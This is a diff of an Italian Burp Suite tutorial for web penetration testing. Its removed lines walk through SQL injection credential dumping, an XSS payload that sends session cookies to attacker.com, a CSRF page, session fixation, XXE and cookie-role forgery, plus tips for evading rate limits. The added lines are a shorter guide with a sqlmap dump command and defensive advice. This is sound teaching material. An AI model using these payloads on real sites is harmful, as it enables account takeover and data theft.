-Intruder Python-scriptable, molto più veloce di Intruder standard.
-
-**Uso:**
-
-1. Send request to Turbo Intruder
-2. Modifica script Python
-3. Run
-
-**Script esempio - Race condition:**
-
-```python
-def queueRequests(target, wordlists):
-    engine = RequestEngine(endpoint=target.endpoint,
-                          concurrentConnections=30)
-    
-    # Invia 100 richieste simultanee
-    for i in range(100):
-        engine.queue(target.req, gate='race1')
-    
-    # Release tutte insieme
-    engine.openGate('race1')
-```
-
-Utile per race condition, bypass rate limiting, concurrency issues.
-
-## Scenari Pratici Penetration Testing
-
-### Scenario 1: SQL Injection Discovery ed Exploitation
-
-**Obiettivo:** Trovare e sfruttare SQLi in parametro GET.
-
-**Step 1: Identificazione**
-
-* Naviga: [https://target.com/product?id=5](https://target.com/product?id=5)
-* Proxy → HTTP history → Send to Repeater
-
-**Step 2: Test basic SQLi**
-
-```http
-GET /product?id=5' HTTP/1.1
-```
-
-Response: SQL syntax error → Vulnerable
-
-**Step 3: Identifica numero colonne**
-
-```http
-GET /product?id=5 ORDER BY 1-- HTTP/1.1  → OK
-GET /product?id=5 ORDER BY 2-- HTTP/1.1  → OK
-GET /product?id=5 ORDER BY 3-- HTTP/1.1  → OK
-GET /product?id=5 ORDER BY 4-- HTTP/1.1  → Error
-```
-
-→ 3 colonne
-
-**Step 4: UNION exploitation**
-
-```http
-GET /product?id=-1 UNION SELECT NULL,username,password FROM users-- HTTP/1.1
-```
-
-Response:
-
-```
-username: admin
-password: 5f4dcc3b5aa765d61d8327deb882cf99 (MD5 hash)
-```
-
-**Step 5: Cracka hash con [Hashcat](/articoli/hashcat/)**
+Quando Repeater ti dà un sospetto, salva la richiesta in un file con **Copy to file** e passala a [sqlmap](/articoli/sqlmap/). Porta con sé cookie e intestazioni:
 
 ```bash
-echo "5f4dcc3b5aa765d61d8327deb882cf99" > hash.txt
-hashcat -m 0 hash.txt rockyou.txt
+sqlmap -r request.txt -p id --batch --dump -T users
 ```
 
-→ password: password
+Nel laboratorio ha estratto la tabella `users`, ma ha anche provocato 39 errori sul server. Su un sito di produzione chiedi prima e limita il test al parametro sospetto.
 
-**Step 6: Login con admin:password**
+## Collaborator: le falle che non rispondono
 
-Per exploitation automatica usa [SQLMap](/articoli/sqlmap/) con request file da Burp.
+A volte il server esegue il tuo payload ma non mostra niente. **Collaborator**, solo nella Professional, ti dà un indirizzo unico. Lo inserisci nella richiesta con **Insert Collaborator payload**: se il server lo contatta, hai la prova.
 
-### Scenario 2: XSS Discovery e Weaponization
+È utile per SSRF (il server visita un indirizzo scelto da te), XXE e command injection cieca. Un semplice contatto DNS però non basta: può venire da un antivirus o da un filtro. Guarda chi ha chiamato e con quale protocollo.
 
-**Obiettivo:** Trovare XSS reflected e rubare session cookie.
+## Estensioni Burp Suite da installare
 
-**Step 1: Identifica reflection point**
+Si trovano in **Extensions → BApp Store**. Queste funzionano anche nella Community:
 
-* Search form: [https://target.com/search?q=test](https://target.com/search?q=test)
-* Proxy → Send to Repeater
+| Estensione | A che cosa serve |
+| --- | --- |
+| **Autorize** | Ripete ogni richiesta con un utente meno potente |
+| **Param Miner** | Cerca parametri nascosti |
+| **JWT Editor** | Legge e modifica i token JWT |
+| **Turbo Intruder** | Manda moltissime richieste, utile per le race condition |
+| **Logger++** | Registra e filtra le richieste di tutti gli strumenti |
 
-**Step 2: Test XSS payloads**
+Parti da Autorize: gli errori nei permessi sono frequenti e nessuno scanner li capisce bene.
 
-```http
-GET /search?q=<script>alert(1)</script> HTTP/1.1
-```
+## Lo scanner di Burp Suite Professional
 
-Response: `<h1>Results for <script>alert(1)</script></h1>`
-→ Payload riflesso, ma `<script>` strippato
+Da **Dashboard → New scan** inserisci l'indirizzo e scegli una modalità. **Lightweight** dura al massimo 15 minuti ed è un buon inizio. Lo scanner manda dati veri nei moduli: può creare ordini, inviare email o cancellare contenuti. Escludi queste pagine e controlla a mano ogni risultato.
 
-**Step 3: Bypass filter**
+## Come difendersi da questi attacchi
 
-```http
-GET /search?q=<img src=x onerror=alert(1)> HTTP/1.1
-```
+Bloccare Burp non serve: cambia solo lo strumento. Conta quello che fa il server.
 
-Response: `<h1>Results for <img src=x onerror=alert(1)></h1>`
-→ Executed!
+- **Controlla tutto sul server**: prezzo, ruolo e proprietario non si leggono mai dal browser.
+- **Usa query con parametri** contro la SQL injection, e mostra agli utenti errori generici.
+- **Accetta solo i campi previsti**: un campo in più va rifiutato.
+- **Dai la stessa risposta** per utente inesistente e password sbagliata.
+- **Limita i tentativi** di accesso e attiva la verifica in due passaggi.
 
-**Step 4: Cookie stealer payload**
+Nei log cerca molti errori 500 dallo stesso indirizzo, numeri di ordine richiesti in fila e apici o tag HTML nei parametri. Il nome del programma invece si falsifica facilmente.
 
-```http
-GET /search?q=<img src=x onerror=fetch('https://attacker.com/steal?c='+document.cookie)> HTTP/1.1
-```
+## Problemi comuni con Burp Suite
 
-**Step 5: URL encode e invia a vittima**
+| Problema | Causa | Soluzione |
+| --- | --- | --- |
+| Il sito non si carica | L'intercettazione è attiva | Premi Forward o spegnila |
+| Errore di certificato | Manca il certificato di Burp | Importalo fra le autorità |
+| Nessuna richiesta nella cronologia | Il browser non usa il proxy | Controlla indirizzo e porta, o usa quello di Burp |
+| Porta 8080 occupata | La usa un altro programma | Cambia porta nelle impostazioni del Proxy |
+| Un'app del telefono non funziona | Accetta solo il suo certificato | Usa una versione di prova dell'app o un dispositivo di laboratorio |
+| Burp è lento | Poca memoria o troppo traffico | Imposta lo scope e chiudi le schede inutili |
 
-```
-https://target.com/search?q=%3Cimg+src%3Dx+onerror%3Dfetch%28%27https%3A%2F%2Fattacker.com%2Fsteal%3Fc%3D%27%2Bdocument.cookie%29%3E
-```
+## Burp Suite o OWASP ZAP: le alternative
 
-**Step 6: Attacker server riceve:**
+| Programma | Sceglilo se |
+| --- | --- |
+| Burp Suite Community | Vuoi imparare i test a mano, con molte guide disponibili |
+| Burp Suite Professional | Fai test per lavoro |
+| ZAP | Vuoi uno scanner gratuito e open source |
+| Caido | Cerchi un proxy più recente e leggero |
 
-```
-GET /steal?c=session=abc123xyz456
-```
+Per chi comincia il consiglio è Burp Community: laboratori e guide usano quasi sempre quello. ZAP è la scelta giusta quando serve uno scanner senza spendere.
 
-Vedi [XSS Advanced](/articoli/xss/) per payloads completi.
+## Imparare Burp Suite: Academy e certificazione
 
-### Scenario 3: CSRF Token Bypass
+La **[Web Security Academy](https://portswigger.net/web-security)** di PortSwigger è gratuita, con laboratori pratici nel browser. Inizia da SQL injection, controllo degli accessi e XSS: bastano Proxy e Repeater.
 
-**Obiettivo:** Bypass CSRF protection ed esegui azione privilegiata.
+La certificazione si chiama **Burp Suite Certified Practitioner (BSCP)**. Vale cinque anni e per l'esame serve un abbonamento Professional attivo.
 
-**Step 1: Analizza richiesta legittima**
+## Domande frequenti
 
-```http
-POST /account/change-email HTTP/1.1
-Content-Type: application/x-www-form-urlencoded
+**Usare Burp Suite è legale?** Sì. È illegale usarlo su siti altrui senza permesso scritto. Per esercitarti scegli i laboratori gratuiti.
 
-email=new@test.com&csrf_token=abc123xyz
-```
+**Burp Suite è uno scanner di vulnerabilità?** Anche, ma solo nella Professional. Nella Community trovi le falle a mano.
 
-**Step 2: Send to Repeater, rimuovi CSRF token**
+**Burp Suite si usa ancora?** Sì, è uno degli strumenti più usati nei test sulle applicazioni web ed è aggiornato spesso.
 
-```http
-POST /account/change-email HTTP/1.1
+**Quali sono i limiti di Burp Suite?** La Community non salva i progetti, la Professional costa, e nessuna delle due capisce da sola la logica del tuo sito.
 
-email=new@test.com
-```
+**Burp Suite funziona online?** No, è un programma da installare sul computer.
 
-Response: 200 OK, email changed!
-→ CSRF token non validato!
+## Fonti
 
-**Step 3: Crafta CSRF attack HTML**
-
-```html
-<html>
-<body>
-<form action="https://target.com/account/change-email" method="POST">
-<input type="hidden" name="email" value="attacker@evil.com">
-<input type="submit" value="Click here for prize!">
-</form>
-</body>
-</html>
-```
-
-**Step 4: Host su attacker.com, invia link a vittima**
-
-**Step 5: Vittima clicca → Email cambiata senza consenso**
-
-### Scenario 4: API Authentication Bypass
-
-**Obiettivo:** Bypassare autenticazione API testando diversi metodi HTTP.
-
-**Step 1: Request normale (autenticata)**
-
-```http
-GET /api/admin/users HTTP/1.1
-Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...
-```
-
-Response: 200 OK, lista users
-
-**Step 2: Rimuovi Authorization header**
-
-```http
-GET /api/admin/users HTTP/1.1
-```
-
-Response: 401 Unauthorized
-
-**Step 3: Test altri metodi HTTP**
-
-```http
-HEAD /api/admin/users HTTP/1.1
-```
-
-Response: 200 OK (headers only, no body)
-→ Bypass parziale
-
-```http
-OPTIONS /api/admin/users HTTP/1.1
-```
-
-Response: 200 OK, CORS headers exposed
-
-**Step 4: Test HTTP verb tampering**
-
-```http
-POST /api/admin/users HTTP/1.1
-X-HTTP-Method-Override: GET
-```
-
-Response: 200 OK, lista users senza auth!
-→ Vulnerable!
-
-Vedi [API Hacking](/articoli/api-modern-web-attacks-guida-completa/) per tecniche complete.
-
-### Scenario 5: Session Fixation Attack
-
-**Obiettivo:** Fixare session ID vittima per session hijacking.
-
-**Step 1: Ottieni session ID**
-
-```http
-GET / HTTP/1.1
-```
-
-Response:
-
-```
-Set-Cookie: PHPSESSID=attacker_controlled_123
-```
-
-**Step 2: Verifica se app accetta session ID arbitrario**
-
-```http
-GET / HTTP/1.1
-Cookie: PHPSESSID=attacker_controlled_123
-```
-
-Response: 200 OK
-→ Session ID accettato!
-
-**Step 3: Invia link a vittima con session ID fixato**
-
-```
-https://target.com/?PHPSESSID=attacker_controlled_123
-```
-
-**Step 4: Vittima fa login con session fixata**
-
-**Step 5: Attacker usa stesso session ID**
-
-```http
-GET /profile HTTP/1.1
-Cookie: PHPSESSID=attacker_controlled_123
-```
-
-→ Logged in as victim!
-
-## Burp Collaborator: Out-of-Band Attacks
-
-Burp Collaborator è server PortSwigger per rilevare vulnerabilità blind (SSRF, XXE, DNS exfiltration).
-
-### Uso Collaborator
-
-1. Burp menu → Burp Collaborator client
-2. "Copy to clipboard" → Ottieni subdomain unico (es: abc123.burpcollaborator.net)
-3. Usa in payloads
-
-**Esempio - Blind SSRF:**
-
-```http
-POST /api/webhook HTTP/1.1
-
-url=http://abc123.burpcollaborator.net
-```
-
-**Collaborator client mostra:**
-
-```
-DNS lookup: abc123.burpcollaborator.net
-HTTP request: GET / 
-Source IP: 10.0.0.50 (internal IP del server target!)
-→ SSRF confirmed
-```
-
-**Esempio - XXE Data Exfiltration:**
-
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE foo [
-<!ENTITY % xxe SYSTEM "http://abc123.burpcollaborator.net/xxe">
-%xxe;
-]>
-```
-
-Collaborator riceve richiesta → XXE vulnerability confirmed.
-
-## Decoder e Comparer
-
-### Decoder
-
-Tool per encoding/decoding rapido.
-
-```
-Decoder tab → Paste data
-
-Decode as:
-- URL
-- HTML
-- Base64
-- Hex
-- ASCII hex
-- Gzip
-- JWT
-
-Encode as:
-- (stessi formati)
-```
-
-**Esempio pratico:**
-
-Cookie interceptato: `dXNlcj1hZG1pbjtyb2xlPXVzZXI%3D`
-
-1. Decoder → Decode as URL: `dXNlcj1hZG1pbjtyb2xlPXVzZXI=`
-2. Decoder → Decode as Base64: `user=admin;role=user`
-3. Modifica: `user=admin;role=admin`
-4. Encoder → Base64: `dXNlcj1hZG1pbjtyb2xlPWFkbWlu`
-5. Encoder → URL: `dXNlcj1hZG1pbjtyb2xlPWFkbWlu%3D`
-6. → Usa nuovo cookie in richiesta
-
-### Comparer
-
-Confronta due risposte per identificare differenze minime.
-
-1. Repeater → Send richiesta 1 → Right-click response → Send to Comparer
-2. Modifica richiesta → Send richiesta 2 → Send to Comparer
-3. Comparer tab → Compare (words/bytes)
-
-**Uso pratico:**
-
-Request 1: /user?id=1 → Response A
-Request 2: /user?id=2 → Response B
-
-Comparer evidenzia:
-
-* Bytes differenti (user data changed)
-* Timing differences (SQL injection blind timing-based)
-* Response length variations
-
-Utile per blind SQLi, user enumeration, behavior analysis.
-
-## Scope e Target Management
-
-### Definire Scope
-
-Focus testing su target specifici.
-
-1. Target → Scope → Add
-2. Protocol: https
-3. Host: target.com
-4. File: ^/api/.\*$ (regex, solo /api/)
-
-**Benefici:**
-
-* Proxy intercetta solo in-scope items
-* Scanner testa solo scope
-* Riduce noise da CDN, analytics, ads
-
-### Site Map
-
-```
-Target → Site map
-
-Mostra:
-- Struttura completa applicazione scoperta
-- Endpoints testati
-- Issues trovati per path
-```
-
-**Funzionalità:**
-
-```
-Right-click branch → Engagement tools:
-- Spider this branch
-- Active scan
-- Compare site maps
-- Discover content (forced browsing)
-```
-
-**Discover content** usa wordlist integrata per trovare directory/file non linkati.
-
-## Troubleshooting e Best Practices
-
-### Certificate Errors Persistenti
-
-**Problema:** Browser ancora mostra certificate warnings.
-
-**Fix:**
-
-1. Verifica certificato Burp installato correttamente
-2. Firefox: about:config → security.enterprise\_roots.enabled → true
-3. Chrome/Chromium: Aggiungi flag --ignore-certificate-errors (SOLO per testing)
-4. Restart browser completamente
-
-### Burp Non Intercetta Traffico
-
-**Checklist:**
-
-* Proxy configurato in browser (127.0.0.1:8080)
-* Intercept is ON in Burp
-* Burp effettivamente in ascolto (Proxy → Options → Running)
-* Firewall non blocca localhost:8080
-* Certificato CA installato per HTTPS
-
-### Performance Optimization
-
-```bash
-# Aumenta memoria Java per Burp
-java -jar -Xmx4g burpsuite.jar
-```
-
-**In Burp:**
-
-* Scanner → Live passive scanning → Paused (se non serve)
-* Proxy → Options → Miscellaneous → Maximum items in Proxy history: 1000
-
-### Integration con ffuf/SQLMap
-
-**Burp → ffuf:**
-
-```bash
-# Esporta richiesta da Burp
-Right-click request → Copy as curl command
-
-# Converti in ffuf format
-ffuf -request burp_request.txt -w wordlist.txt
-```
-
-**Burp → SQLMap:**
-
-```bash
-# Salva richiesta in file
-Right-click → Save item → request.txt
-
-# SQLMap testing
-sqlmap -r request.txt --batch --level 3 --risk 2
-```
-
-Vedi [ffuf Guide](/articoli/ffuf/) per directory fuzzing integration.
-
-## Tabella Vulnerabilità vs Burp Tool
-
-| Vulnerabilità            | Tool Burp Primario      | Tool Secondario | Automated (Pro)         |
-| ------------------------ | ----------------------- | --------------- | ----------------------- |
-| SQL Injection            | Repeater                | Intruder        | Scanner                 |
-| XSS (Reflected)          | Repeater                | Intruder        | Scanner                 |
-| XSS (Stored)             | Repeater                | -               | Scanner                 |
-| CSRF                     | Repeater                | -               | Scanner (partial)       |
-| SSRF                     | Repeater + Collaborator | -               | Scanner + Active Scan++ |
-| XXE                      | Repeater + Collaborator | -               | Scanner                 |
-| Path Traversal           | Intruder                | Repeater        | Scanner                 |
-| Authentication Bypass    | Repeater                | Intruder        | -                       |
-| Authorization Flaws      | Autorize extension      | Repeater        | -                       |
-| Sensitive Data Exposure  | Proxy + Logger++        | -               | Passive Scanner         |
-| Insecure Deserialization | Repeater                | -               | Scanner                 |
-| Command Injection        | Repeater                | Intruder        | Scanner                 |
-| Open Redirect            | Repeater                | Intruder        | Scanner                 |
-| Session Fixation         | Repeater                | -               | -                       |
-| Race Conditions          | Turbo Intruder          | -               | -                       |
-
-## FAQ Burp Suite
-
-**Burp Community è sufficiente per imparare?**
-
-Sì, assolutamente. Community ha Proxy, Repeater, Intruder (limitato) ed Extender - sufficienti per imparare basi. Scanner automatico e Intruder veloce richiedono Pro, ma per manual testing Community è ottimo.
-
-**Come velocizzare Intruder in Community?**
-
-Intruder Community è throttled intenzionalmente. Alternative:
-
-* Turbo Intruder extension (veloce, richiede Python scripting)
-* [ffuf](/articoli/ffuf/) per fuzzing veloce esterno
-* Passa a Burp Professional
-
-**Burp può testare mobile app?**
-
-Sì. Configura proxy sul dispositivo mobile:
-
-1. Device: WiFi settings → Manual proxy → IP\_KALI:8080
-2. Installa certificato Burp su mobile
-3. Intercetta traffico app normalmente
-
-Per app con certificate pinning serve Frida/objection bypass.
-
-**Come salvare stato progetto in Community?**
-
-Community non supporta save/restore. Workaround:
-
-* Esporta items manualmente (Right-click → Save items)
-* Usa Logger++ per logging persistente
-* Screenshot/note di findings critici
-
-Professional supporta project save/load completo.
-
-**Burp rileva automaticamente tutte le vulnerabilità?**
-
-No. Scanner Pro trova molte vulnerabilità comuni ma:
-
-* Business logic flaws richiedono manual testing
-* Complex authentication bypasses richiedono creatività
-* Race conditions richiedono test manuali
-* Authorization issues richiedono Autorize extension + manual verification
-
-Burp è strumento, non sostituto del pentester.
-
-**Posso usare Burp per testing API GraphQL?**
-
-Sì. Burp intercetta GraphQL queries normalmente. Extension consigliate:
-
-* InQL Scanner (GraphQL introspection)
-* GraphQL Raider
-
-Vedi [GraphQL Security](/articoli/graphql-exploitation/) per tecniche specifiche.
-
-**Come gestire rate limiting durante Intruder?**
-
-```
-Intruder → Options → Request Engine:
-- Number of threads: 1-5 (lento)
-- Delay between requests: 1000ms (1 secondo)
-- Throttle: 50 requests/minute
-
-Oppure:
-- Usa session handling per refresh token
-- Rotate IP con proxy
-- Spread attack su tempo lungo
-```
-
-***
-
-## Supporta HackIta e Testa la Tua Sicurezza
-
-Se questa guida ti è stata utile, considera di supportare HackIta:
-
-**💰 Supporto:** Contribuisci allo sviluppo di contenuti gratuiti su cybersecurity visitando [hackita.it/supporto](/supporto) - ogni donazione aiuta a creare guide sempre più approfondite.
-
-**🔒 Servizi Professionali:** Vuoi testare la sicurezza della tua azienda, sito web o applicazione? HackIta offre servizi professionali di penetration testing e security assessment. Scopri di più su [hackita.it/servizi](/servizi) per migliorare la postura di sicurezza della tua organizzazione.
-
-***
-
-**Link Utili:**
-
-* [Burp Suite Documentation](https://portswigger.net/burp/documentation)
-* [PortSwigger Web Security Academy](https://portswigger.net/web-security) (training gratuito)
-* [SQLMap Integration](/articoli/sqlmap/)
-* [XSS Exploitation](/articoli/xss/)
-* [ffuf Web Fuzzing](/articoli/ffuf/)
-
-**Disclaimer Legale:** Burp Suite è tool legale per security testing autorizzato. L'utilizzo su applicazioni web senza esplicito consenso scritto del proprietario costituisce reato penale (accesso abusivo a sistema informatico, art. 615-ter c.p.). Usa solo su sistemi di tua proprietà o in contesto di penetration test formalmente autorizzato con scope e regole di engagement definite.
+- [PortSwigger: edizioni e prezzo di Burp Suite](https://portswigger.net/burp/pro)
+- [PortSwigger Docs: installare Burp Suite](https://portswigger.net/burp/documentation/desktop/getting-started/system-requirements)
+- [PortSwigger Docs: certificato del proxy](https://portswigger.net/burp/documentation/desktop/external-browser-config/certificate)
